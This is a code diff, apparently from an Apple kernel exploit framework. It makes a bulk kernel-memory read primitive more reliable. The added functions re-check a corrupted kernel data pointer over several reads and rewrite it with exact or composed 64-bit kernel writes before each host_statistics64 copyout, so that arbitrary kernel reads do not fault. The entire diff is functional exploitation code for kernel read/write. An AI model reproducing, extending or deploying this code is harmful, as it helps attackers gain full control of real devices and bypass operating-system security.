@@ -12,6 +12,13 @@ static const uint64_t kBulkPageSize = 0x4000ULL;
 static const NSUInteger kBulkPrimeCalls = 16;
 static const NSUInteger kBulkWindowLimit = 262144;
 static const NSUInteger kBulkPollLimit = 524288;
+// A two-map max carrier can complete its final mapped store after the first
+// clean observation of the cache data field. Require consecutive matching
+// reads before declaring a retarget settled, and re-verify through the ack
+// cache immediately before every copyout dereferences the field.
+static const NSUInteger kBulkPointerStabilityReads = 3;
+static const useconds_t kBulkPointerStabilityDelayUS = 20 * 1000;
+static const NSUInteger kBulkPointerVerifyRounds = 3;
 static const uint64_t kBulkSessionLimitMilliseconds =
     30ULL * 60ULL * 1000ULL;
 #if !KRW_SETUP_ONLY
@@ -465,6 +472,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                              error:(NSError **)error {
     uint64_t start = mach_absolute_time();
     uint64_t observed = 0;
+    NSUInteger stable = 0;
     while (BulkElapsedMilliseconds(start) <= 1500) {
         NSError *pollError = nil;
         if (![self copyBulkReadAcknowledgedPointer:&observed
@@ -474,7 +482,12 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                 pollError.localizedDescription ?: @"unknown"]
                              code:85 error:error];
         }
-        if (observed == value) return YES;
+        if (observed == value) {
+            if (++stable >= kBulkPointerStabilityReads) return YES;
+            usleep(kBulkPointerStabilityDelayUS);
+            continue;
+        }
+        stable = 0;
         usleep(1000);
     }
     return [self fail:[NSString stringWithFormat:
@@ -536,6 +549,55 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     return YES;
 }
 
+// Re-verify the cache data field through the ack cache immediately before a
+// copyout dereferences it. The ack cache observes the field's storage without
+// dereferencing the target, so a delayed two-map store that landed after the
+// retarget read-back is caught here; repair through the composed zero+max or
+// exact path and re-wait. A signed variant surviving this window would make
+// the kernel's rate-limited host_statistics64 copyout fault on it.
+- (BOOL)confirmBulkReadPointerForCopyout:(NSError **)error {
+    for (NSUInteger attempt = 0; attempt < kBulkPointerVerifyRounds;
+         ++attempt) {
+        uint64_t observed = 0;
+        NSError *readError = nil;
+        if (![self copyBulkReadAcknowledgedPointer:&observed
+                                             error:&readError]) {
+            return NO;
+        }
+        if (observed == _bulk.currentData) {
+            return YES;
+        }
+        [self emit:[NSString stringWithFormat:
+            @"KBULK RETARGET_VERIFY attempt=%lu observed=%@ expected=%@",
+            (unsigned long)attempt, KRWHex64(observed),
+            KRWHex64(_bulk.currentData)]];
+        _bulk.pointerUncertain = YES;
+        KRWModelLoadResult *zeroResult = nil;
+        KRWModelLoadResult *maxResult = nil;
+        BOOL issued = BulkUsesComposedExactWrite(&_target) ?
+            [self composedWrite64AtAddress:_bulk.control + 0x18
+                                     value:_bulk.currentData
+                           zeroLoadResult:&zeroResult
+                            maxLoadResult:&maxResult
+                                    error:error] :
+            [self write64ExactAtAddress:_bulk.control + 0x18
+                                  value:_bulk.currentData
+                                  error:error];
+        if (issued &&
+            ![self waitForBulkReadDataPointer:_bulk.currentData
+                                        error:error]) {
+            issued = NO;
+        }
+        [self releaseObservedLoadResult:zeroResult];
+        [self releaseObservedLoadResult:maxResult];
+        _bulk.pointerUncertain = NO;
+        if (!issued) return NO;
+    }
+    return [self fail:[NSString stringWithFormat:
+        @"bulk pointer verification did not converge expected=%@",
+        KRWHex64(_bulk.currentData)] code:85 error:error];
+}
+
 - (BOOL)bulkReadAtAddress:(uint64_t)address
                    output:(void *)output
                      size:(size_t)size
@@ -587,6 +649,12 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         if (_bulk.currentData != windowStart &&
             ![self setBulkReadDataPointer:windowStart forceExact:NO
                                     error:error]) {
+            return NO;
+        }
+        // Runs every window, including unchanged-pointer iterations: a late
+        // store from the previous retarget can corrupt the field between
+        // windows.
+        if (![self confirmBulkReadPointerForCopyout:error]) {
             return NO;
         }
 
